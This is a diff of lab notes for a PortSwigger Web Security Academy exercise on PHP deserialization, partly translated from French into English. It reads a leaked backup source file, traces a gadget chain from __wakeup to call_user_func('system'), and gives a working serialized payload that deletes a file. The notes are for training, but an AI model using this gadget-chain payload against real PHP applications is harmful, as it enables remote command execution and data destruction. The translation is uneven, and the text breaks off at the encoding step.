@@ -1,14 +1,33 @@
 ---
+description: >-
+  Customize String for Php Gadget Chain Deserialization notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: box-open
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Customize String for Php Gadget Chain Deserialization
 
-# Chaîne personnalisée pour une désérialisation PHP (gadget chain)
-
-### Developing a custom gadget chain for PHP deserialization
+### Developing a Custom Gadget Chain for PHP Deserialization
 
 {% embed url="https://portswigger.net/web-security/deserialization/exploiting/lab-deserialization-developing-a-custom-gadget-chain-for-php-deserialization" %}
 
-L’application stocke la session dans une **cookie sérialisée + encodée en Base64**. Lors de la désérialisation, certains **magic methods** s’exécutent automatiquement (notamment `__wakeup()`), ce qui ouvre la voie à une chaîne de gadgets menant à une exécution de commande.
+The application stores the session in a serialised **cookie + encoded in Base64**. During deserialization, some **magic methods** run automatically (notably `__wakeup()`), opening the way for a gadgets chain leading to command execution.
 
 ```
 Tzo0OiJVc2VyIjoyOntzOjg6InVzZXJuYW1lIjtzOjY6IndpZW5lciI7czoxMjoiYWNjZXNzX3Rva2VuIjtzOjMyOiJyOXphcmJxN3ZncmxrdTY1dTdyb3dzeW9wODN4aWtoYyI7fQ%3d%3d
@@ -20,7 +39,7 @@ O:4:"User":2:{s:8:"username";s:6:"wiener";s:12:"access_token";s:32:"r9zarbq7vgrl
 ```
 {% endcode %}
 
-On retrouve le commentaire suivant
+The following comment is provided:
 
 ```html
     <!-- TODO: Refactor once /cgi-bin/libs/CustomTemplate.php is updated -->
@@ -28,13 +47,13 @@ On retrouve le commentaire suivant
 
 <figure><img src="../../.gitbook/assets/{CD49F9AE-153B-46E9-B9E6-0746158B077A}.png" alt=""><figcaption></figcaption></figure>
 
-Fichier lisible avec le \~
+File readable with \~
 
 ```
 /cgi-bin/libs/CustomTemplate.php~
 ```
 
-#### 1) Analyse du code (fichier backup `CustomTemplate.php~`)
+#### 1) Code Analysis (`CustomTemplate.php~` Backup File)
 
 ```php
 <?php
@@ -98,65 +117,65 @@ class DefaultMap {
 ?>
 ```
 
-#### Point d’entrée automatique : `CustomTemplate::__wakeup()`
+#### Automatic Input Point: `CustomTemplate::__wakeup()`
 
 * Pendant `unserialize()`, PHP appelle automatiquement `__wakeup()`.
 * Ici, `__wakeup()` appelle `build_product()`.
 
-#### Propagation vers `Product`
+#### Propagation Vers `Product`
 
 `build_product()` fait :
 
 * `new Product($this->default_desc_type, $this->desc)`
 
-Et dans `Product::__construct()` :
+And in `Product::__construct()`:
 
 * `$this->desc = $desc->$default_desc_type;`
 
-Donc **le code tente d’accéder à une propriété dynamique** sur l’objet `$desc`, avec comme nom la valeur contrôlable `$default_desc_type`.
+So **code attempts to access a dynamic property** on the `$desc` object, with `$default_desc_type` as the controllable value.
 
-#### Gadget décisif : `DefaultMap::__get($name)`
+#### Deciding Gadget: `DefaultMap::__get($name)`
 
 Si `$desc` est un objet `DefaultMap` :
 
-* il n’a pas de propriété réelle appelée `HTML_DESC` / `TEXT_DESC` / ou autre chaîne qu’on impose,
-* donc PHP déclenche `__get($name)`,
-* `__get()` fait : `call_user_func($this->callback, $name)`.
+* it has no real property called `HTML_DESC` / `TEXT_DESC` / or other chain that is imposed,
+* so PHP triggers `__get($name)`,
+* `__get()` made: `call_user_func($this->callback, $name)`.
 
 Si on met `callback = "system"`, on obtient `system($name)`.
 
-#### 2) Objectif de la chaîne
+#### 2) Chain Objective
 
-Exécuter :
+Run:
 
 * `system("rm /home/carlos/morale.txt")`
 
-#### 3) Construction de la chaîne (logique)
+#### 3) Chain Construction (logical)
 
 On fabrique un objet :
 
 * `CustomTemplate->default_desc_type` = **"rm /home/carlos/morale.txt"**\
-  (ce sera le “nom de propriété” demandé à `DefaultMap`, donc l’argument passé à `system`)
-* `CustomTemplate->desc` = **objet DefaultMap**
+(this will be the property name of `DefaultMap`, so the argument passed to `system`)
+* `CustomTemplate->desc` = **DefaultMap object**
 * `DefaultMap->callback` = **"system"**
 
-Déroulé à la désérialisation :
+Derived from deserialization:
 
-1. `unserialize()` → appelle `CustomTemplate::__wakeup()`
-2. `__wakeup()` → `build_product()` → instancie `Product`
-3. `Product::__construct()` fait `$desc->$default_desc_type`
-4. `$desc` est `DefaultMap` et la propriété n’existe pas → `DefaultMap::__get($name)`
-5. `__get()` → `call_user_func("system", $name)` → exécute la commande
+1. `unserialize()` → calls `CustomTemplate::__wakeup()`
+2. `__wakeup()` → `build_product()` → `Product`
+3. `Product::__construct()` makes `$desc->$default_desc_type`
+4. `$desc` is `DefaultMap` and the property does not exist → `DefaultMap::__get($name)`
+5. `__get()` → `call_user_func("system", $name)` → executes the command
 
-#### 4) Payload PHP sérialisé (attention aux longueurs)
+#### 4) Serialized PHP Payload (attention to Lengths)
 
-Payload sérialisé :
+Serialized Payload:
 
 ```json
 O:14:"CustomTemplate":2:{s:17:"default_desc_type";s:26:"rm /home/carlos/morale.txt";s:4:"desc";O:10:"DefaultMap":1:{s:8:"callback";s:6:"system";}}
 ```
 
-#### Encodage Base64 pour la cookie
+#### Base64 Encoding for Cookie
 
 Commande :
 
